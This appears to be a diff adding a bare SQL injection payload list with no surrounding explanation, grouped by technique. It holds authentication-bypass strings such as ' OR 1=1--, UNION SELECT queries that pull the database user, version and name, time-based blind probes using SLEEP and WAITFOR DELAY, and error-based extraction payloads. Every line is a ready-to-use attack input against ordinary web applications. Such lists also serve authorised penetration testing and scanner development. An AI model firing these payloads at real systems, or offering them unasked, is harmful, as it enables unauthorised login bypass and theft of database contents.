@@ -1,0 +1,22 @@
+# === BASIC SQLI ===
+' OR 1=1--
+' OR '1'='1
+' OR "1"="1"
+admin' --
+admin' #
+' OR 1=1 /*
+
+# === UNION BASED ===
+' UNION SELECT 1,2,user(),4,5--
+') UNION SELECT version(), database()#
+' UNION ALL SELECT null,null,null--
+
+# === TIME BASED / BLIND ===
+1 AND (SELECT * FROM (SELECT(SLEEP(5)))a)
+1 AND sleep(5)--
+'; WAITFOR DELAY '0:0:5'--
+1 AND (SELECT 9999 FROM (SELECT(SLEEP(5)))A)
+
+# === ERROR BASED ===
+' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT @@version),0x7e))--
+' AND (SELECT 1 FROM(SELECT COUNT(*),Concat((SELECT database()),0x3a,FLOOR(RAND(0)*2))y FROM information_schema.tables GROUP BY y)x)--
